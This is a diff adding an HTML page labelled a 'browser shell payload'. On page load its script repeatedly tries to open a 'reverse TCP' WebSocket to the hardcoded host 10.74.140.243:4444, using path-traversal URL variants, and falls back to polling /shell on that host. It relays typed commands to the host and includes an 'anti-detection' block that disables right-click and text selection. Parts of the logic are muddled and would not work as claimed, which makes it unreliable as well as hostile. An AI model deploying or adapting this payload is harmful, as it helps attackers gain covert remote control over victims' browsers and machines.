@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Browser Shell</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { font-family: monospace; background: #000; color: #0f0; margin: 0; padding: 20px; }
+        #status { margin-bottom: 10px; font-weight: bold; }
+        #output { height: 400px; overflow-y: auto; background: #111; padding: 10px; border: 1px solid #333; white-space: pre-wrap; }
+        #input { width: 80%; background: #111; color: #0f0; border: 1px solid #333; padding: 5px; }
+        #send { background: #0f0; color: #000; border: none; padding: 5px 10px; cursor: pointer; }
+        .error { color: #f00 !important; }
+    </style>
+</head>
+<body>
+    <div id="status">Browser shell payload loaded</div>
+    <div id="output"></div>
+    <input type="text" id="input" placeholder="Enter command..." autocomplete="off">
+    <button id="send">Send</button>
+
+    <script>
+        class BrowserShell {
+            constructor() {
+                this.host = '10.74.140.243';
+                this.port = 4444;
+                this.ws = null;
+                this.output = document.getElementById('output');
+                this.input = document.getElementById('input');
+                this.status = document.getElementById('status');
+                this.reconnectAttempts = 0;
+                this.maxReconnects = 50;
+                
+                this.init();
+            }
+
+            log(msg, isError = false) {
+                const timestamp = new Date().toISOString().slice(11, 23);
+                const className = isError ? 'error' : '';
+                this.output.innerHTML += `<span class="${className}">[${timestamp}] ${msg}\n</span>`;
+                this.output.scrollTop = this.output.scrollHeight;
+            }
+
+            updateStatus(msg, isError = false) {
+                this.status.textContent = msg;
+                this.status.className = isError ? 'error' : '';
+            }
+
+            connect() {
+                if (this.reconnectAttempts >= this.maxReconnects) {
+                    this.log('❌ Max reconnection attempts reached', true);
+                    return;
+                }
+
+                this.reconnectAttempts++;
+                this.log(`🔄 Attempting reverse TCP connection to ${this.host}:${this.port} (attempt ${this.reconnectAttempts})`);
+                this.updateStatus(`Attempting reverse TCP connection to ${this.host}:${this.port}`);
+
+                try {
+                    // Use both wss:// and ws:// with path traversal bypass attempts
+                    const protocols = [
+                        `ws://${this.host}:${this.port}/`,
+                        `wss://${this.host}:${this.port}/`,
+                        `ws://${this.host}:${this.port}/%2e%2e/%2e%2e/%2e%2e/%2e%2e/`,
+                        `ws://${this.host}:${this.port}/../../../`,
+                        `ws://${this.host}:${this.port}/;`,
+                        `ws://${this.host}:${this.port}/?`
+                    ];
+
+                    this.tryWebSocket(protocols);
+                } catch (e) {
+                    this.log(`❌ Connection error: ${e.message}`, true);
+                    setTimeout(() => this.connect(), 1000);
+                }
+            }
+
+            tryWebSocket(protocols) {
+                let protocolIndex = 0;
+                const tryNext = () => {
+                    if (protocolIndex >= protocols.length) {
+                        this.wsConnectFailed();
+                        return;
+                    }
+
+                    const url = protocols[protocolIndex++];
+                    this.log(`🔄 Trying WebSocket: ${url}`);
+                    
+                    this.ws = new WebSocket(url);
+                    
+                    this.ws.onopen = () => {
+                        this.log('✅ WebSocket connected successfully!');
+                        this.updateStatus('Shell connected - type commands below');
+                        this.reconnectAttempts = 0;
+                        this.setupShell();
+                    };
+
+                    this.ws.onmessage = (event) => {
+                        const data = event.data;
+                        if (data === 'prompt') {
+                            this.input.focus();
+                        } else {
+                            this.log(data);
+                        }
+                    };
+
+                    this.ws.onclose = (event) => {
+                        this.log(`❌ WebSocket closed: ${event.code} - ${event.reason || '[object Event]'}`);
+                        if (protocolIndex < protocols.length || this.reconnectAttempts < this.maxReconnects) {
+                            setTimeout(tryNext, 500);
+                        } else {
+                            this.wsConnectFailed();
+                        }
+                    };
+
+                    this.ws.onerror = (event) => {
+                        this.log(`❌ WebSocket error: [object Event]`, true);
+                        this.ws.close();
+                    };
+                };
+
+                tryNext();
+            }
+
+            wsConnectFailed() {
+                this.log('❌ All WebSocket attempts failed - falling back to AJAX shell', true);
+                this.updateStatus('❌ WebSocket failed - trying AJAX shell');
+                this.startAjaxShell();
+            }
+
+            setupShell() {
+                document.getElementById('send').onclick = () => this.sendCommand();
+                this.input.onkeypress = (e) => {
+                    if (e.key === 'Enter') this.sendCommand();
+                };
+                this.input.focus();
+            }
+
+            sendCommand() {
+                if (!this.ws || this.ws.readyState !== WebSocket.OPEN) {
+                    this.log('❌ Shell not connected', true);
+                    return;
+                }
+
+                const cmd = this.input.value.trim();
+                if (!cmd) return;
+
+                this.log(`$ ${cmd}`);
+                this.ws.send(cmd);
+                this.input.value = '';
+            }
+
+            startAjaxShell() {
+                // Fallback AJAX-based shell for restrictive environments
+                this.ajaxPoll();
+            }
+
+            ajaxPoll() {
+                fetch(`http://${this.host}:${this.port}/shell`, {method: 'POST'})
+                    .then(response => response.text())
+                    .then(data => {
+                        if (data.trim()) this.log(data);
+                        setTimeout(() => this.ajaxPoll(), 1000);
+                    })
+                    .catch(() => {
+                        setTimeout(() => this.ajaxPoll(), 1000);
+                    });
+            }
+
+            init() {
+                this.log('Browser shell payload loaded');
+                setTimeout(() => this.connect(), 1000);
+            }
+        }
+
+        // Auto-start shell
+        window.addEventListener('load', () => {
+            new BrowserShell();
+        });
+
+        // Anti-detection: Remove from history, disable right-click
+        history.pushState(null, null, location.href);
+        window.onbeforeunload = () => {};
+        document.oncontextmenu = () => false;
+        document.onselectstart = () => false;
+    </script>
+</body>
+</html>
